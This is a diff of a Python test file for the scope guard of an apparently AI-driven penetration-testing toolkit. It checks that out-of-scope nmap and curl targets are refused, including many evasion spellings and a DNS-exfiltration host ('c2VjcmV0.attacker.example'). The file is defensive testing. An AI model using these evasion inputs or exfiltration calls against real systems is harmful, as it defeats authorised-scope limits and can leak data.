@@ -149,7 +149,7 @@ def kit(tmp_path, monkeypatch):
     monkeypatch.setenv("MORDECAI_T_SECRET", "sk-should-not-leak")
     saved = []
     scope = {"allowed": ["10.0.0.0/24", "web.lab"], "protected": ["10.0.0.1"]}
-    names = {"web.lab": ["10.0.0.80"], "evil.example": ["203.0.113.9"], "split.lab": ["10.0.0.9", "203.0.113.9"]}
+    names = {"web.lab": ["10.0.0.80"], "evil.example": ["203.0.113.9"], "evil.sh": ["203.0.113.9"], "split.lab": ["10.0.0.9", "203.0.113.9"]}
     vt = VulnTools({"extra_tools": ["slowtool"]}, tmp_path / "case" / "vuln_assessment",
                    scope=lambda: (scope["allowed"], scope["protected"]), on_saved=lambda p, k: saved.append((p, k)),
                    resolve=lambda h: names.get(h, []))
@@ -163,7 +163,7 @@ def test_check_refuses(kit):
     assert vt.check("nmap", ["-sT", "10.0.0.0/26"], ["10.0.0.0/26"]) == []          # a subnet inside the scope
     assert vt.check("curl", ["-sk", "https://web.lab:8443/login"], ["web.lab"]) == []  # hostname -> in-scope address
     assert vt.check("nmap", ["-sT", "10.0.0.5"], ["10.0.0.0/24"]) == []           # host inside a listed CIDR
-    assert vt.check("curl", ["-sSILk", "-o", "data.txt", "-D", "head.txt", "--compressed", "--connect-timeout", "5", "--fail", "10.0.0.5:8080/a/b?c=d"], ["10.0.0.5"]) == []
+    assert vt.check("curl", ["-sSIk", "-o", "data.txt", "-D", "head.txt", "--compressed", "--connect-timeout", "5", "--fail", "10.0.0.5:8080/a/b?c=d"], ["10.0.0.5"]) == []
     cases = {
         ("hydra", ("-l", "admin", "10.0.0.5"), ("10.0.0.5",)): "allowlist",
         ("nmap", ("10.0.1.5",), ("10.0.1.5",)): "outside the authorized scope",
@@ -292,3 +292,88 @@ def test_check_finds_hosts_however_they_are_written(kit):
     for (tool, args), want in cases.items():
         assert any(want in p for p in vt.check(tool, list(args), ["10.0.0.5"])), (tool, args)
     assert vt.check("curl", ["-sk", "-o", "../page.html", "http://10.0.0.5/"], ["10.0.0.5"]) == []  # still the case folder
+
+def test_scan_urls_and_resolved_scope(kit, tmp_path, monkeypatch):
+    from test_hardening import gate
+    vt, scope, _ = kit
+    for prefix in ("", "https://"):
+        url = prefix + "10.0.0.5/" + "x" * 300 + "?file=download.example/file&build=1.2.3"
+        assert not vt.check("curl", [url], ["10.0.0.5"])
+    assert not vt.check("curl", ["--output=data.txt", "--dump-header=headers.txt",
+                                  "--url=web.lab/page?name=other.example"], ["web.lab"])
+    assert vt.check("curl", ["remote.sh/index"], ["10.0.0.5"])
+    assert vt.check("curl", ["-4K", "cfg", "https://10.0.0.5/"], ["10.0.0.5"])
+    ok = "http://10.0.0.5/"
+    for other in (["-A", "-o", "203.0.113.9"], ["-e", "-D", "evil.example"], ["-A", "-o", "evil.sh"], ["http:///203.0.113.9/"],
+                  ["http:/203.0.113.9/"], ["--url=http:/203.0.113.9/"], ["--resolve", "10.0.0.5:80:203.0.113.9"],
+                  ["--connect-to", "::203.0.113.9:80"], ["203.0.113.%39"], ["0xcb.0.113.9"], ["0313.0.113.9"], ["203.0.113.9:"],
+                  ["{203.0.113.9}"], ["203.0.113.[9-9]"], ["-x203.0.113.9:80"], ["-sxevil.example"], ["evil_.example"],
+                  ["10.0.0.5\\@203.0.113.9"], ["\uff12\uff10\uff13.0.113.9"], ["[::ffff:203.0.113.9]"], ["--url", "@urls"],
+                  ["--expand-connect-to", "::x"], ["--variable", "a=1"],
+                  ["-L"], ["-sSLo", "page.html"], ["-kL"], ["--location"], ["--location-trusted"], ["--follow"]):
+        assert vt.check("curl", [*other, ok], ["10.0.0.5"]), other
+    for files in (["-so", "page.html"], ["-sSo", "page.html"], ["-b", "cookies.txt", "-c", "cookies.txt"], ["--cacert", "ca.pem"],
+                  ["--stderr", "err.log"], ["-sD", "headers.txt"], ["--connect-timeout", "5"], ["-H", "X-Path:/admin"],
+                  ["-w", "%{http_code}:/%{size_download}\\n"], ["-A", "Mozilla/5.0 (X11; rv:109.0) Chrome/120.0.0.0"]):
+        assert not vt.check("curl", [*files, ok], ["10.0.0.5"]), files
+    vt.allow += ["grype", "testssl.sh"]
+    monkeypatch.setattr("mordecai.tools.vulnscan.shutil.which", lambda t: "/usr/bin/" + t)
+    vt.raw.mkdir(parents=True)
+    (vt.raw / "hosts").write_text("203.0.113.9")
+    for tool, *args in (["nmap", "203.0.113.-"], ["nmap", "10.0.0.5-"], ["nmap", "10.0.0.5,0-255"], ["nmap", "10.0.0.5,7"], ["nmap", "web.lab/16"],
+                        ["nmap", "--iR", "100"], ["nmap", "-iL=x"], ["nmap", "-D203.0.113.9,ME"], ["whatweb", "10.0.0.5-10.0.0.9"],
+                        ["whatweb", "10.0.0.5:255.255.255.0"], ["snmpwalk", "udp:203.0.113.9:161"], ["snmpwalk", "udp6:[2001:db8::9]:161"],
+                        ["nmap", "10.0.0.5-cdn.evil.example"], ["curl", "-s", "10.0.0.5-cdn.evil.example/x"], ["curl", "a@127.2/"],
+                        ["dig", "@2001:db8::9", "web.lab"], ["dig", "@::1", "web.lab"], ["gobuster", "-u203.0.113.9"], ["smbmap", "-Hevil.example"], ["gobuster", "-u10.0.0.5/24"],
+                        ["sslyze", "10.0.0.5:443{203.0.113.9}"], ["nikto", "-h", "hosts"], ["testssl.sh", "-iL", "x"], ["arp-scan", "-l"]):
+        assert vt.check(tool, args, ["10.0.0.5", "web.lab"]), (tool, args)
+    for tool, *args in (["grype", "dir:/usr/share/app"], ["nmap", "-sT", "-p", "22,80,8000-8100", "-T4", "-oNout.nmap", "10.0.0.5"],
+                        ["ffuf", "-w", "/usr/share/w.txt:FUZZ", "-u", "http://web.lab/FUZZ"], ["searchsploit", "windows", "10.0.19041.1"],
+                        ["trivy", "image", "alpine:3.18"], ["grype", "docker:nginx:1.25.3"], ["nmap", "-oX", "web_10.9.9.9_443.xml", "web.lab"],
+                        ["nuclei", "-u", "http://web.lab", "-H", "X-Version:1.2"], ["nmap", "-p", "T:80,U:53", "10.0.0.0/28"], ["nuclei", "-u", "10.0.0.5,web.lab"], ["snmpwalk", "-v2c", "udp:10.0.0.5:161"]):
+        assert not vt.check(tool, args, ["10.0.0.5", "web.lab", "10.0.0.0/28"]), (tool, args)
+    assert vt.check("nmap", ["split.lab"], ["split.lab"])  # not listed by name, and one address is outside
+    scope["allowed"].append("*.lab")
+    assert not vt.check("nmap", ["split.lab"], ["split.lab"])
+    g = gate(tmp_path, asked := [])
+    g.allowed_targets, g.protected_assets = scope["allowed"], ["10.0.0.80"]
+    run = next(t for t in vt.tools() if t.name == "vuln_run")
+    args = run.prepare({"tool": "curl", "args": ["web.lab"], "targets": ["web.lab"], "resolved": {}})
+    d = asyncio.run(g.authorize("vuln_run", args, "", "a"))
+    assert d.allowed and "PROTECTED ASSET" in asked[-1]
+    vt.resolve = lambda h: ["10.0.0.81"]
+    assert "changed addresses" in asyncio.run(run.handler(**args))
+
+
+def test_only_names_the_scope_lists_are_looked_up_and_they_are_in_scope(kit, tmp_path):
+    from test_hardening import gate
+    vt, scope, _ = kit
+    looked = []
+    vt.resolve = lambda h: looked.append(h) or ["203.0.113.7"]
+    scope["allowed"] = ["10.0.0.0/24", "*.corp.example"]  # a network and names together, as in SETUP.md
+    g = gate(tmp_path, asked := [])
+    g.allowed_targets = scope["allowed"]
+    run = next(t for t in vt.tools() if t.name == "vuln_run")
+
+    def ask(host):
+        args = run.prepare({"tool": "curl", "args": [host], "targets": [host]})
+        return args, asyncio.run(g.authorize("vuln_run", args, "", "vuln_assessor"))
+    _, d = ask("c2VjcmV0.attacker.example")  # a DNS query could carry data out before anyone is asked
+    assert not d.allowed and not asked and not looked
+    g.protected_assets = ["dc.corp.example"]
+    for spelled in ("dc.corp.example", "dc.corp.example.", " DC.corp.example. "):
+        asked.clear()
+        assert ask(spelled)[1].allowed and "PROTECTED ASSET" in asked[-1], spelled
+    looked.clear()
+    args, d = ask("portal.corp.example")
+    assert d.allowed and "203.0.113.7" in asked[-1] and looked == ["portal.corp.example"]
+    assert "REFUSED" not in asyncio.run(run.handler(**args))
+
+
+def test_concurrent_scans_keep_both_outputs(kit):
+    vt, _, _ = kit
+
+    async def run():
+        await asyncio.gather(*(vt.run("nmap", [ip], [ip]) for ip in ["10.0.0.3", "10.0.0.4"]))
+    asyncio.run(run())
+    assert len(list(vt.raw.glob("*_nmap.txt"))) == 2
